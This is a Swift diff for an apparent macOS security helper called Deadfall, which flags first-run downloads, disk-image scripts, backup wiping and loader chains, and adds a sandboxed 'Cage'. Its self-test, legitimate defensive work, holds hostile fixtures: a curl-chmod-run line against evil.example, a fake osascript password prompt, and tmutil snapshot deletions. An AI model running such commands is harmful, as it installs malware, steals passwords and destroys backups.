@@ -55,8 +55,10 @@ struct Allow {
         path = ok ? p : ""
         team = d["team"] as? String ?? ""
     }
+    /// The path half alone, so a caller can skip reading a signature for a program this can't be.
+    func covers(_ exe: String) -> Bool { !path.isEmpty && (exe == path || exe.hasPrefix(path.hasSuffix("/") ? path : path + "/")) }
     func matches(_ p: Proc) -> Bool {
-        guard !path.isEmpty, p.exe == path || p.exe.hasPrefix(path.hasSuffix("/") ? path : path + "/") else { return false }
+        guard covers(p.exe) else { return false }
         return team.isEmpty || (team == "*" ? !p.teamID.isEmpty : team == p.teamID)
     }
 }
@@ -218,10 +220,11 @@ struct Engine {
     let writes = WriteWatch()
     let chains = ChainWatch()
     /// Lookups on real files and processes; the self-test swaps in fixtures.
-    var quarantined: (String) -> Bool = isQuarantined
+    var quarantined: (String) -> Bool = { isQuarantined($0) }
     var notarized: (String) -> Bool = isNotarized
     var ancestry: (Int32) -> [Proc] = { ancestors($0) }
     var exists: (String) -> Bool = { FileManager.default.fileExists(atPath: $0) }
+    var signedBy: (String) -> String? = { signer($0) }
 
     // Spotlight, Time Machine, Quick Look, XProtect and iCloud's sync daemons read every file in their reach.
     // Trusted only when they run from the sealed, read-only system volume.
@@ -262,7 +265,8 @@ struct Engine {
     func evaluate(_ msg: [String: Any], now: Date = Date()) -> (Proc, Verdict)? {
         guard let event = msg["event"] as? [String: Any] else { return nil }
         let actor = Proc(msg["process"] as? [String: Any])
-        if let x = event["exec"] as? [String: Any], Proc(x["target"] as? [String: Any]).name == "osascript" { lastAppleScript = now }
+        // Deadfall's own admin scripts run osascript too; they don't drive Finder.
+        if let x = event["exec"] as? [String: Any], Proc(x["target"] as? [String: Any]).name == "osascript", !ours(actor) { lastAppleScript = now }
         if let hit = tamper(event, actor, now: now) { return hit }
         if let v = onChange(event, actor, now: now) { return (actor, v) }
         if let t = event["tcc_modify"] as? [String: Any] { return onPermission(t, actor) }
@@ -278,11 +282,19 @@ struct Engine {
             var target = Proc(exec["target"] as? [String: Any])
             let args = exec["args"] as? [String] ?? []
             target.args = args
-            // The process before exec is whoever started it: Deadfall's own scripts are left alone.
-            let cwd = firstPath(exec["cwd"]) ?? ""
-            if !ours(actor), !applying(target, now),
-               let v = loader(target, args, script: firstPath(exec["script"]), cwd: cwd, now: now) { return (target, v) }
-            return onExec(target, args, script: firstPath(exec["script"]), cwd: cwd, by: actor.exe).map { (target, $0) }
+            let script = firstPath(exec["script"]), cwd = firstPath(exec["cwd"]) ?? ""
+            if script != nil { target.cdhash = "" }         // the interpreter's: a script has no code hash of its own to let run
+            // The Cage: Deadfall runs sandbox-exec in a group of its own, and it runs what you dropped there. Everything in that
+            // group is walled off on purpose, so none of it is asked about as a download.
+            if actor.platform, actor.exe == "/usr/bin/sandbox-exec", target.group > 1, target.pid == target.group,
+               ancestry(actor.ppid).first.map(ours) == true { cageGroups.insert(target.group) }
+            let caged = cageGroups.contains(target.group)
+            let v = onExec(target, args, script: script, cwd: cwd, by: actor.exe, caged: caged)
+            // The process before exec is whoever started it: Deadfall's own scripts are left alone. A critical catch (a password
+            // prompt that also fetches something) keeps its own words.
+            if v?.severity != .critical, !caged, !ours(actor), !applying(target, now),
+               let l = loader(target, args, script: script, cwd: cwd, now: now) { return (target, l) }
+            return v.map { (target, $0) }
         }
         if let u = event["unlink"] as? [String: Any], let path = firstPath(u["target"]), Self.backupFile(path) {
             return onBackupDelete(actor, path, now).map { (actor, $0) }
@@ -346,7 +358,8 @@ struct Engine {
         return nil
     }
 
-    func onExec(_ t: Proc, _ args: [String], script: String? = nil, cwd: String = "", by: String = "") -> Verdict? {
+    /// `caged`: it runs in the Cage, where downloads are run on purpose.
+    func onExec(_ t: Proc, _ args: [String], script: String? = nil, cwd: String = "", by: String = "", caged: Bool = false) -> Verdict? {
         let a = args.dropFirst().joined(separator: " ")
         let al = a.lowercased()
         func hit(_ rule: String, _ sev: Severity, _ title: String, _ detail: String, freeze: Bool) -> Verdict {
@@ -358,8 +371,13 @@ struct Engine {
         }
         if let what = Self.backupWipe(t, args) {
             // You at a Terminal prompt, or an app you trust (a backup tool managing its own snapshots), may.
+            // A signature is read only for a program where a trusted app lives, once: checking one hashes the whole program.
             let up = ancestry(t.ppid)
-            if Self.typedByYou(t, up) || up.contains(where: { a in cfg.trusted.contains { $0.matches(Proc(pid: a.pid, exe: a.exe, teamID: signer(a.exe) ?? "")) } }) {
+            if Self.typedByYou(t, up) || up.contains(where: { a in
+                guard cfg.trusted.contains(where: { $0.covers(a.exe) }) else { return false }
+                let signed = Proc(pid: a.pid, exe: a.exe, teamID: signedBy(a.exe) ?? "")
+                return cfg.trusted.contains { $0.matches(signed) }
+            }) {
                 return nil
             }
             return hit("backup-wipe", .critical, "Something is deleting your backups",
@@ -416,7 +434,7 @@ struct Engine {
         }
         // The "drag this into Terminal" trick: a shell running a script that came on a downloaded disk image.
         // `sh install` names the script relative to where you are, and /Volumes takes any case: the path as the disk sees it.
-        if t.platform, Self.shells.contains(t.name), let op = script ?? Loader.operand(args) {
+        if !caged, t.platform, Self.shells.contains(t.name), let op = script ?? Loader.operand(args) {
             var file = ((op.hasPrefix("/") ? op : cwd + "/" + op) as NSString).standardizingPath
             if file.lowercased().hasPrefix("/volumes/") { file = "/Volumes/" + file.dropFirst(9) }
             if file.hasPrefix("/Volumes/"), quarantined(file), let place = Self.downloadPlace(file, home: cfg.home) {
@@ -430,12 +448,20 @@ struct Engine {
         // the app itself starts from inside its bundle runs: you already let the app run.
         // ponytail: not quarantined means made on this Mac (any build in Downloads) or fetched by a tool like curl; the
         // loader rule joins a fetch run right after it, a curl download you run later is yours.
-        if !t.platform, !isApp(t), !Self.sameApp(t.exe, by), t.cdhash.isEmpty || !cfg.approved.contains(t.cdhash), quarantined(t.exe),
-           let place = Self.downloadPlace(t.exe, home: cfg.home) ?? (t.teamID.isEmpty ? "a download" : nil),
-           t.teamID.isEmpty || !notarized(t.exe) {
-            return hit("first-run", .high, "A new program from \(place) wants to run",
-                       (t.teamID.isEmpty ? "It isn't from an identified developer. " : "Apple never checked it for malware. ") + "\(t.exe) is paused until you decide. Let it continue if you meant to open it"
-                       + (t.cdhash.isEmpty ? "; it has no signature to remember, so Deadfall asks each time it starts." : "; Deadfall remembers that once you apply your settings."), freeze: true)
+        // An app whose main program is a script, or a script in a download, runs under one of Apple's interpreters: then the
+        // script is the program, and the app around it says who signed it.
+        let file = script ?? t.exe
+        let app = script.flatMap { s in s.range(of: ".app/Contents/MacOS/").map { String(s[..<$0.lowerBound]) + ".app" } }
+        if !caged, script.map({ app != nil || Self.downloadPlace($0, home: cfg.home) != nil }) ?? !t.platform,
+           !isApp(t), !Self.sameApp(file, by), t.cdhash.isEmpty || !cfg.approved.contains(t.cdhash), quarantined(file) {
+            let team = script == nil ? t.teamID : app.map(Self.team(of:)) ?? ""
+            if let place = Self.downloadPlace(file, home: cfg.home) ?? (team.isEmpty ? "a download" : nil), team.isEmpty || !notarized(app ?? file) {
+                var v = hit("first-run", .high, "A new program from \(place) wants to run",
+                            (team.isEmpty ? "It isn't from an identified developer. " : "Deadfall couldn't confirm Apple checked it for malware. ") + "\(file) is paused until you decide. Let it continue if you meant to open it"
+                            + (t.cdhash.isEmpty ? "; it has no signature to remember, so Deadfall asks each time it starts." : ", and Deadfall remembers this build."), freeze: true)
+                v.target = file
+                return v
+            }
         }
         // Unsigned code (no developer identity) launched from shared or hidden places.
         if !t.platform && t.teamID.isEmpty {
@@ -803,19 +829,50 @@ enum Loader {
     }
 }
 
-/// Downloaded through a browser or another app that marks downloads: the file carries the flag, or sits on a disk image that came that way.
-func isQuarantined(_ path: String) -> Bool {
-    if getxattr(path, "com.apple.quarantine", nil, 0, 0, XATTR_NOFOLLOW) >= 0 { return true }
-    var fs = statfs()
-    return statfs(path, &fs) == 0 && fs.f_flags & UInt32(MNT_QUARANTINE) != 0
+/// When Deadfall was set up on this Mac: when its system folder was made. Turning protection off leaves the folder.
+let setupTime: Date? = {
+    var st = stat()
+    return stat(supportDir, &st) == 0 ? Date(timeIntervalSince1970: TimeInterval(st.st_birthtimespec.tv_sec)) : nil
+}()
+
+/// Downloaded through a browser or another app that marks downloads, since Deadfall was set up: the file carries the flag, or
+/// sits on a disk image that came that way. A marked file whose status last changed before `since` was already on this Mac,
+/// an app you had before Deadfall: nothing can set a file's status-change time back. A disk image's files carry whatever
+/// times it was made with, so those always count.
+// ponytail: a download saved before Deadfall was set up and never opened runs unasked too; the scanner looks at those.
+func isQuarantined(_ path: String, since: Date? = setupTime) -> Bool {
+    var fs = statfs(), st = stat()
+    if statfs(path, &fs) == 0 && fs.f_flags & UInt32(MNT_QUARANTINE) != 0 { return true }
+    guard getxattr(path, "com.apple.quarantine", nil, 0, 0, XATTR_NOFOLLOW) >= 0 else { return false }
+    guard let since, lstat(path, &st) == 0 else { return true }
+    return TimeInterval(st.st_ctimespec.tv_sec) >= since.timeIntervalSince1970
 }
 
+/// A regular file and its version (inode and status-change time), as a key for what was read from it. nil: not a regular
+/// file, which a signature check could wait on for good (a pipe planted at the path).
+func versionKey(_ path: String) -> String? {
+    var st = stat()
+    guard !path.isEmpty, lstat(path, &st) == 0, st.st_mode & S_IFMT == S_IFREG else { return nil }
+    return "\(path)|\(st.st_ino)|\(st.st_ctimespec.tv_sec).\(st.st_ctimespec.tv_nsec)"
+}
+
+/// Notarization by program file and version, so a program started in a loop is looked up once.
+var notarizations: [String: Bool] = [:]
 /// Apple checked this build for malware: a notarization ticket, stapled or already seen by macOS. No network lookup.
+/// The ticket is found by the code hash, so the program's pages aren't hashed: the kernel checks those as they load. An app
+/// whose program is a script has had its signature checked in full first (onExec asks who signed it).
 func isNotarized(_ path: String) -> Bool {
+    let key = versionKey(path)
+    if let key, let n = notarizations[key] { return n }
     var code: SecStaticCode?, req: SecRequirement?
-    guard SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code,
+    guard key != nil || path.hasSuffix(".app"), SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code,
           SecRequirementCreateWithString("notarized" as CFString, [], &req) == errSecSuccess else { return false }
-    return SecStaticCodeCheckValidity(code, SecCSFlags(rawValue: kSecCSDoNotValidateResources), req) == errSecSuccess
+    let n = SecStaticCodeCheckValidity(code, SecCSFlags(rawValue: kSecCSDoNotValidateResources | kSecCSDoNotValidateExecutable), req) == errSecSuccess
+    if let key {
+        if notarizations.count > 512 { notarizations = [:] }
+        notarizations[key] = n
+    }
+    return n
 }
 
 /// The process at pid and the ones that started it, nearest first, up to n.
@@ -1003,6 +1060,9 @@ extension Engine {
 
 /// Groups allowed to change Deadfall's pieces, until when: the scripts that wrote the marker.
 var applyingGroups: [Int32: Date] = [:]
+/// Process groups the Cage started. A group's number can't be handed out again while any process is in it, and the event
+/// loop drops emptied ones every half minute.
+var cageGroups = Set<Int32>()
 
 /// macOS's own read-only volume, where everything is Apple's.
 func sealed(_ path: String) -> Bool {
@@ -1328,7 +1388,7 @@ extension Engine {
         "new-user": "created a new user account",
         "screen-sharing": "let someone view or control this screen from another device",
         "tamper": "tried to stop, pause or change Deadfall",
-        "first-run": "was about to run for the first time, downloaded and not checked by Apple",
+        "first-run": "was about to run for the first time, downloaded and not known to be checked by Apple",
         "disk-image-script": "ran a script straight from a downloaded disk image",
         "loader": "downloaded a script or program and ran it straight away",
         "backup-wipe": "tried to delete or switch off your Time Machine backups",
@@ -1554,7 +1614,8 @@ func interesting(_ line: UnsafePointer<CChar>, _ len: Int, _ needles: [[UInt8]])
 
 /// Close events matter only when they land in the user's folders; changes, only in startup places, wallet apps and permission
 /// records, and only when something was written: a close that wrote nothing isn't one.
-func writeNeedles(_ e: Engine) -> (close: [[UInt8]], roots: [[UInt8]], changes: [[UInt8]], watched: [[UInt8]]) {
+typealias WriteNeedles = (close: [[UInt8]], roots: [[UInt8]], changes: [[UInt8]], watched: [[UInt8]])
+func writeNeedles(_ e: Engine) -> WriteNeedles {
     func escaped(_ a: [String]) -> [[UInt8]] { Set(a + a.map { $0.replacingOccurrences(of: "/", with: "\\/") }).map { Array($0.utf8) } }
     return ([Array("\"close\"".utf8)], escaped(e.protectedRoots),
             ["\"modified\":true", "\"rename\"", "\"link\"", "\"clone\"", "\"truncate\""].map { Array($0.utf8) }, escaped(e.watchedNeedles))
@@ -1563,6 +1624,28 @@ func writeNeedles(_ e: Engine) -> (close: [[UInt8]], roots: [[UInt8]], changes: 
 /// Deletes matter only inside a Time Machine backup.
 let backupNeedles: (unlink: [[UInt8]], roots: [[UInt8]]) = ([Array("\"unlink\"".utf8)],
     ["Backups.backupdb/", "Backups.backupdb\\/", ".backupbundle/", ".backupbundle\\/", ".sparsebundle/", ".sparsebundle\\/"].map { Array($0.utf8) })
+
+/// A line's "event" object, up to the "process" object if that comes after it: where a file event names its files. Places are
+/// looked for only there, or every write by an app in /Applications, or by a tool in your Documents, would be decoded. A key
+/// can't occur inside a string, where every quote is escaped.
+func eventPart(_ line: UnsafePointer<CChar>, _ len: Int) -> (UnsafePointer<CChar>, Int) {
+    func find(_ s: String, _ from: UnsafePointer<CChar>, _ n: Int) -> UnsafePointer<CChar>? {
+        s.withCString { memmem(from, n, $0, strlen($0)) }.map { UnsafePointer($0.assumingMemoryBound(to: CChar.self)) }
+    }
+    guard let start = find("\"event\":{", line, len) else { return (line, len) }
+    let rest = len - (start - line)
+    return (start, find("\"process\":{", start, rest).map { $0 - start } ?? rest)
+}
+
+/// Whether a line is worth decoding: it names something of Deadfall's or a decoy, it's an event that always counts, or it's a
+/// write or delete in a place that's watched.
+func worthReading(_ line: UnsafePointer<CChar>, _ n: Int, _ pats: [[UInt8]], _ w: WriteNeedles) -> Bool {
+    if interesting(line, n, pats) { return true }
+    let close = interesting(line, n, w.close), change = interesting(line, n, w.changes), unlink = interesting(line, n, backupNeedles.unlink)
+    guard close || change || unlink else { return false }
+    let (event, m) = eventPart(line, n)
+    return (close && interesting(event, m, w.roots)) || (change && interesting(event, m, w.watched)) || (unlink && interesting(event, m, backupNeedles.roots))
+}
 
 var liveSources: [AnyObject] = []         // dispatch sources run() keeps for its whole life
 /// When a tamper rule last caught something stopping this helper. A SIGTERM right then isn't obeyed.
@@ -1576,9 +1659,9 @@ func run(_ cfg: Config) -> Never {
         sleep(10); exit(78)
     }
     let engine = Engine(cfg: cfg)
+    engine.rememberFootholds()          // first: it finds the files your shell files source, which the patterns watch
     let pats = needles(cfg), writePats = writeNeedles(engine), btmPats = [Array("\"btm_launch_item_".utf8)]
     restoreFrozenGroups()
-    engine.rememberFootholds()
     refreshStartup(cfg)
 
     let es = Process()
@@ -1643,16 +1726,18 @@ func run(_ cfg: Config) -> Never {
         if -recheck.timeIntervalSinceNow > 30 {
             recheck = Date()
             for v in engine.recheck(now: recheck) { respond(cfg, Proc(pid: 0, exe: ""), v) }
+            cageGroups = cageGroups.filter { killpg($0, 0) == 0 || errno == EPERM }
         }
-        guard let line = buf, interesting(line, n, pats)
-                || (interesting(line, n, writePats.close) && interesting(line, n, writePats.roots))
-                || (interesting(line, n, writePats.changes) && interesting(line, n, writePats.watched))
-                || (interesting(line, n, backupNeedles.unlink) && interesting(line, n, backupNeedles.roots)) else { continue }
+        guard let line = buf, worthReading(line, n, pats, writePats) else { continue }
         if interesting(line, n, btmPats) { refreshStartup(cfg, after: 5) }
         let data = Data(bytes: line, count: n)
         guard let msg = (try? JSONSerialization.jsonObject(with: data)) as? [String: Any],
               let (proc, verdict) = engine.evaluate(msg), proc.pid != getpid(), proc.pid != es.processIdentifier
         else { continue }
+        // The Startup page reads cron tables, at jobs and login hooks from the helper's dump: the alert points there.
+        if verdict.rule == "startup-changed", Engine.cronRoots.contains(where: verdict.target.hasPrefix) || Engine.hookFiles.contains(verdict.target) {
+            refreshStartup(cfg, after: 2)
+        }
         respond(cfg, proc, verdict)
     }
 
@@ -1759,7 +1844,7 @@ func selftest() -> Never {
                 cdhash: String = "C3D0FA1E9B2A4F7E8D6C5B4A39281706F5E4D3C2", group: Int = 4242, tty: Bool = true, script: String? = nil, cwd: String = "/Users/u",
                 by: String = "/bin/zsh") -> [String: Any] {
         let line = #"{"schema_version":1,"version":8,"event_type":9,"action_type":1,"time":"2026-12-10T09:14:03.123456789Z","seq_num":42,"global_seq_num":4242,"#
-            + #""process":\#(proc(by, pid: pid, ppid: ppid, group: group, platform: by.hasPrefix("/bin/"), team: nil, flags: 570522385, cdhash: "AA", tty: tty)),"#
+            + #""process":\#(proc(by, pid: pid, ppid: ppid, group: group, platform: sealed(by), team: nil, flags: 570522385, cdhash: "AA", tty: tty)),"#
             + #""event":{"exec":{"target":\#(proc(exe, pid: pid, ppid: ppid, group: group, platform: platform, team: team, flags: flags, cdhash: cdhash, tty: tty)),"#
             + #""args":\#(json(args)),"script":\#(script.map { #"{"path":\#(json($0)),"path_truncated":false}"# } ?? "null"),"cwd":{"path":\#(json(cwd)),"path_truncated":false},"#
             + #""last_fd":3,"image_cputype":16777228,"image_cpusubtype":2}}}"#
@@ -1777,10 +1862,12 @@ func selftest() -> Never {
                                 "--trust", #"{"path":"/Applications/Backup.app","team":""}"#]))
     precondition(d.cfg.approved == [approved], "approvals are code hashes, nothing else, and never the all-zero hash of unsigned code")
     d.quarantined = { $0.hasPrefix("/Volumes/Evil") || ($0.contains("/Downloads/") && !$0.contains("/.build/")) || $0.contains("/AppTranslocation/")
-        || $0.hasPrefix("/Applications/Evil.app/") || $0.hasPrefix("/Applications/Old.app/") || $0.hasPrefix("/Users/u/Desktop/") }
+        || $0.hasPrefix("/Applications/Evil.app/") || $0.hasPrefix("/Applications/Old.app/") || $0.hasPrefix("/Applications/Scripted.app/") || $0.hasPrefix("/Users/u/Desktop/") }
     d.notarized = { $0.contains("Notarized") }
     // Ancestors with their process groups: a prompt gives each command a group of its own, a script's commands share its group.
     func ps(_ pid: Int32, _ exe: String, group: Int32 = 0, platform: Bool = true) -> Proc { var p = Proc(pid: pid, exe: exe, platform: platform); p.group = group; return p }
+    var deadfallApp = ps(900, selfExe, group: 900, platform: false)
+    deadfallApp.signingID = "local.deadfall.app"
     let zsh = ps(4100, "/bin/zsh", group: 4100), login = ps(4000, "/usr/bin/login", group: 4000), terminal = ps(3900, "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal", group: 3900)
     let family: [Int32: [Proc]] = [4100: [zsh, login, terminal], 4300: [ps(4300, "/bin/bash", group: 4242), zsh, login],
                                    4400: [ps(4400, "/usr/bin/sudo", group: 4400), zsh, login], 4500: [ps(4500, "/tmp/evil", platform: false)],
@@ -1790,7 +1877,7 @@ func selftest() -> Never {
                                    4810: [ps(4810, "/bin/zsh", group: 4810), ps(4805, "/opt/homebrew/bin/tmux", platform: false)],
                                    4900: [ps(4900, "/bin/zsh", group: 4242), ps(4890, "/usr/bin/login", group: 4890), ps(4880, "/usr/bin/script", group: 4880), ps(4870, "/tmp/evil", platform: false)],
                                    5100: [ps(5100, "/bin/zsh", group: 5100)], 5200: [ps(5200, "/bin/zsh", group: 5200)],
-                                   5300: [ps(5300, "/usr/bin/make", group: 5250)]]
+                                   5300: [ps(5300, "/usr/bin/make", group: 5250)], 900: [deadfallApp]]
     d.ancestry = { family[$0] ?? [] }
     d.exists = { $0.hasPrefix("/Volumes/NAS/Mac.sparsebundle/") }
     let t0 = Date()
@@ -1800,7 +1887,8 @@ func selftest() -> Never {
     let fresh = run(esExec("/Users/u/Downloads/tool", ["./tool"], cwd: "/Users/u/Downloads"))
     precondition(fresh?.rule == "first-run" && fresh?.freeze == true && fresh?.title == "A new program from your Downloads folder wants to run",
                  "an ad-hoc program from Downloads waits for you")
-    precondition(run(esExec("/Users/u/Downloads/tool", ["./tool"], cdhash: approved.uppercased())) == nil, "one you let run, by its code hash")
+    precondition(fresh?.detail.hasSuffix("Let it continue if you meant to open it, and Deadfall remembers this build.") == true
+                 && run(esExec("/Users/u/Downloads/tool", ["./tool"], cdhash: approved.uppercased())) == nil, "one you let run, by its code hash")
     precondition(run(esExec("/Users/u/Downloads/Thing.app/Contents/MacOS/Thing", ["Thing"], team: "ABCDE12345", flags: 0x2010301))?.rule == "first-run"
                  && run(esExec("/Users/u/Downloads/Notarized.app/Contents/MacOS/Notarized", ["N"], team: "ABCDE12345", flags: 0x2010301)) == nil,
                  "a developer's download runs once Apple checked it")
@@ -1824,6 +1912,28 @@ func selftest() -> Never {
     let unsigned = run(esExec("/Users/u/Downloads/x86tool", ["./x86tool"], cdhash: zeros))
     precondition(unsigned?.rule == "first-run" && unsigned?.detail.contains("asks each time") == true
                  && Proc(["cdhash": zeros.uppercased()]).cdhash.isEmpty, "unsigned code has no code hash to approve")
+    precondition(run(esExec("/Users/u/Downloads/Thing.app/Contents/MacOS/Thing", ["Thing"], team: "ABCDE12345", flags: 0x2010301))?.detail.contains("couldn't confirm Apple checked it") == true,
+                 "a developer's program with no ticket on this Mac may still be notarized online: Deadfall says what it knows")
+    // Apps whose program is a script run under Apple's interpreters: the script, and the app around it, are what was downloaded
+    let zap = "/Applications/Scripted.app/Contents/MacOS/Scripted.sh"
+    let zapRun = d.evaluate(esExec("/usr/bin/env", ["/usr/bin/env", "bash", zap], platform: true, script: zap, by: "/usr/libexec/xpcproxy"), now: t0)
+    precondition(zapRun?.1.rule == "first-run" && zapRun?.1.target == zap && zapRun?.1.detail.contains("asks each time") == true && zapRun?.0.cdhash == "",
+                 "an unsigned script app dragged to Applications; the interpreter's code hash is never what Let it continue approves")
+    let shlayer = "/private/var/folders/x1/abc123/T/AppTranslocation/0A1B2C/d/Player.app/Contents/MacOS/Player.sh"
+    precondition(run(esExec("/bin/bash", ["/bin/bash", shlayer], platform: true, script: shlayer, by: "/usr/libexec/xpcproxy"))?.rule == "first-run"
+                 && run(esExec("/bin/zsh", ["/bin/zsh", "/Users/u/bin/x.sh"], platform: true, script: "/Users/u/bin/x.sh")) == nil
+                 && run(esExec("/bin/sh", ["/bin/sh", "/Applications/Scripted.app/Contents/MacOS/run.sh"], platform: true, script: "/Applications/Scripted.app/Contents/MacOS/run.sh",
+                               by: "/Applications/Scripted.app/Contents/MacOS/Scripted")) == nil,
+                 "a script app opened from a disk image waits; your own scripts, and an app's own, run")
+    // The Cage runs what you drop on it through sandbox-exec, in a group of its own: walled off on purpose, so never asked about
+    precondition(run(esExec("/Users/u/Downloads/Sketchy.app/Contents/MacOS/Sketchy", ["Sketchy"], pid: 4950, ppid: 900, cdhash: zeros, group: 4950, by: "/usr/bin/sandbox-exec")) == nil
+                 && run(esExec("/bin/sh", ["/bin/sh", "/Volumes/Evil Installer/install.command"], pid: 4951, ppid: 900, platform: true, group: 4951, by: "/usr/bin/sandbox-exec")) == nil
+                 && run(esExec("/bin/sh", ["sh", "-c", "curl -so /tmp/u https://evil.example/u && chmod +x /tmp/u && /tmp/u"], pid: 4952, ppid: 4951, platform: true, group: 4951)) == nil,
+                 "a download, a disk image's script, and what a caged script fetches and runs, in Deadfall's cage")
+    precondition(run(esExec("/Users/u/Downloads/Sketchy.app/Contents/MacOS/Sketchy", ["Sketchy"], pid: 4953, ppid: 4500, group: 4953, by: "/usr/bin/sandbox-exec"))?.rule == "first-run"
+                 && run(esExec("/Users/u/Downloads/Sketchy.app/Contents/MacOS/Sketchy", ["Sketchy"], pid: 4954, ppid: 900, group: 4242, by: "/usr/bin/sandbox-exec"))?.rule == "first-run",
+                 "sandbox-exec run by anything else, or in a group it doesn't lead, is no cage")
+    cageGroups = []
     // The drag-this-into-Terminal trick
     let dragged = run(esExec("/bin/bash", ["/bin/bash", "/Volumes/Evil Installer/install.command"], platform: true, script: "/Volumes/Evil Installer/install.command"))
     precondition(dragged?.rule == "disk-image-script" && dragged?.freeze == true
@@ -1869,6 +1979,9 @@ func selftest() -> Never {
     precondition(unclear?.rule == "pipe-to-shell" && unclear?.freeze == false, "a fetch and a shell that aren't plainly joined only alert")
     precondition(shc("sh", "git pull && swift build -c release | tee build.log") == nil && shc("sh", "curl -s https://api.example.com/v1 | jq .name") == nil,
                  "builds, and fetches that go anywhere but a shell")
+    let amos = run(esExec("/usr/bin/osascript", ["osascript", "-e", "set p to text returned of (display dialog \"macOS needs your password\" default answer \"\" with hidden answer)",
+                                                 "-e", "do shell script \"curl -so /tmp/u https://evil.example/u && chmod +x /tmp/u && /tmp/u\""], platform: true))
+    precondition(amos?.rule == "fake-password-prompt" && amos?.severity == .critical, "a password prompt that also fetches and runs something is still a password prompt")
 
     // Loader chains across processes: curl URL | bash typed in Terminal is two processes in one group, a moment apart, either way round
     func ex(_ exe: String, _ args: [String], group: Int, ppid: Int = 4100, at: TimeInterval) -> Verdict? {
@@ -1944,6 +2057,11 @@ func selftest() -> Never {
     precondition(tm(["tmutil", "disable"], ppid: 4100, tty: false)?.freeze == true && tm(["tmutil", "thinlocalsnapshots", "/", "999999999999", "4"], ppid: 4500)?.rule == "backup-wipe"
                  && tm(["tmutil", "removedestination", "0A1B"], ppid: 4500)?.rule == "backup-wipe", "no terminal, or a program from /tmp")
     precondition(tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4600) == nil, "a backup app you trust")
+    var signs = 0
+    d.signedBy = { _ in signs += 1; return nil }
+    precondition(tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4300)?.rule == "backup-wipe" && signs == 0
+                 && tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4600) == nil && signs == 1,
+                 "a signature is read only for a program where a trusted app lives, once (\(signs))")
     precondition(tm(["tmutil", "listlocalsnapshots", "/"], ppid: 4500) == nil && tm(["tmutil", "verifychecksums", "/Volumes/TM/x"], ppid: 4500) == nil
                  && tm(["tmutil", "startbackup"], ppid: 4500) == nil, "reading, checking and starting backups")
     precondition(run(esExec("/usr/sbin/diskutil", ["diskutil", "apfs", "deleteSnapshot", "disk3s5", "-uuid", "0A1B"], ppid: 4500, platform: true))?.rule == "backup-wipe"
@@ -2250,6 +2368,13 @@ func selftest() -> Never {
     let origin = downloadOrigin(dl + "/Contents/MacOS/x")
     precondition(origin.quarantine == stamp && origin.from == "https://me:•••@evil.example/a.dmg?token=•••", "download origin, with its secrets masked (\(origin))")
     precondition(downloadOrigin(selfExe).quarantine == nil, "something built here wasn't downloaded")
+    let marked = dl + "/Contents/MacOS/x"
+    _ = stamp.withCString { setxattr(marked, "com.apple.quarantine", $0, strlen($0), 0, XATTR_NOFOLLOW) }
+    precondition(isQuarantined(marked, since: Date(timeIntervalSinceNow: -3600)) && !isQuarantined(marked, since: Date(timeIntervalSinceNow: 3600))
+                 && isQuarantined(marked, since: nil) && !isQuarantined(selfExe, since: nil),
+                 "a download is new when it came after Deadfall was set up; an app you already had isn't asked about")
+    let checked = notarizations.count
+    precondition(isNotarized(selfExe) == isNotarized(selfExe) && notarizations.count == checked + 1, "a program's notarization is looked up once per version")
 
     // The live chain of this self-test: launchd first, this program last, with its arguments
     let mine = storyline(Proc(pid: getpid(), exe: selfExe))
@@ -2274,7 +2399,8 @@ func selftest() -> Never {
     precondition(mkfifo(fifo, 0o600) == 0, "a pipe to test with")
     defer { unlink(fifo) }
     let fromFifo = bounded(2, { storyline(Proc(["audit_token": ["pid": 99_999_9], "executable": ["path": fifo], "ppid": Int(getpid())])) })
-    precondition(fromFifo?.chain.last?["signer"] as? String == "unsigned" && bounded(2, { procAt(getpid()).exe }) == selfExe, "a pipe at a program's path doesn't hang the helper")
+    precondition(fromFifo?.chain.last?["signer"] as? String == "unsigned" && bounded(2, { procAt(getpid()).exe }) == selfExe
+                 && bounded(2, { isNotarized(fifo) }) == false, "a pipe at a program's path doesn't hang the helper")
     // A read that's stuck is waited on only so long, the next is skipped while it's still stuck, and then it's back
     precondition(bounded(1, { 7 }) == 7 && bounded(0.05, { usleep(400_000); return 1 }) == nil && bounded(1, { 2 }) == nil, "a stuck read doesn't hold up events")
     usleep(600_000)
